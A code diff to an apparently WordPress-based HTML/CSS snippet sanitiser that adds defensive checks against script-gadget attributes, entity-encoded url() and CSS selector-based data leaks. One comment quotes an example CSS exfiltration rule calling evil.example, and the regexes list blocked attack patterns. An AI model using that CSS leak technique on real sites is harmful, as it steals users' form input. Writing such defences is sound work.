@@ -129,6 +129,12 @@ final class Runtime {
 					if ( isset( $seen[$key] ) ) { return $fail( sprintf( 
 			/* translators: Duplicate attribute name. */
 			__( 'Duplicate attribute: %s.', 'sniptidy' ), $key ) ); }
+					// SnipTidy beta.1 (SEC-05): framework directive attributes can turn plain markup into script gadgets.
+					if ( preg_match( '/^data-(?:wp-|bind|on|ng-|v-|x-|hx-|alpine|turbo|bs-content|bs-template)/', $key ) ) {
+						return $fail( sprintf(
+			/* translators: Attribute name. */
+			__( 'Attribute %s is reserved for scripts and is not allowed.', 'sniptidy' ), $key ) );
+					}
 					if ( ! isset( $allowed[$tag][$key] ) && ! preg_match( '/^(?:aria|data)-[a-z0-9_-]+$/D', $key ) ) {
 						return $fail( sprintf( 
 			/* translators: Unsupported attribute name. */
@@ -136,8 +142,9 @@ final class Runtime {
 					}
 					if ( 'style' === $key ) {
 						$why = '';
-						if ( preg_match( '/url\s*\(/i', $attr[3] ) ) { return $fail( 'url() is not allowed in inline styles.' ); }
+						// SnipTidy beta.1 (SEC-01): decode entities first. Browsers decode u&#114;l( to url( before CSS parsing.
 						$style = html_entity_decode( $attr[3], ENT_QUOTES | ENT_HTML5, 'UTF-8' );
+						if ( preg_match( '/url\s*\(|expression\s*\(|image-set\s*\(|@import/i', $style ) || preg_match( '/url\s*\(/i', $attr[3] ) ) { return $fail( __( 'url() is not allowed in inline styles.', 'sniptidy' ) ); }
 						if ( strpbrk( $style, '<>{}\\' ) !== false || ! self::declarations( $style, $line, $why ) ) {
 							return $fail( $why ?: __( 'Unsupported inline style.', 'sniptidy' ) );
 						}
@@ -237,6 +244,12 @@ final class Runtime {
 				if (preg_match('/^,|,\s*,|,$/',$key)) { $reason='Empty selector. Remove the extra comma.'; return false; }
 				if ( ! preg_match( '~^[\w\s.#:,*+>\x7e\[\]="\x27()^$|%-]+$~uD', $key ) || ! self::balanced( $key ) ) {
 					$reason = __( 'Check the selector or unsupported at-rule.', 'sniptidy' ); return false;
+				}
+				// SnipTidy beta.1 (SEC-02): an attribute-value selector plus an external url() can leak form values
+				// (for example input[value^="a"] { background: url(https://evil.example/a) }). Block that combination.
+				if ( preg_match( '/\[[^\]]*=/', $key ) && preg_match( '~url\s*\(~i', $body ) ) {
+					$reason = __( 'Attribute value selectors cannot be combined with url(). Use a class selector instead.', 'sniptidy' );
+					return false;
 				}
 				$line = $base;
 				if ( '' !== trim( $body ) && ! self::declarations( $body, $line, $reason ) ) { return false; }
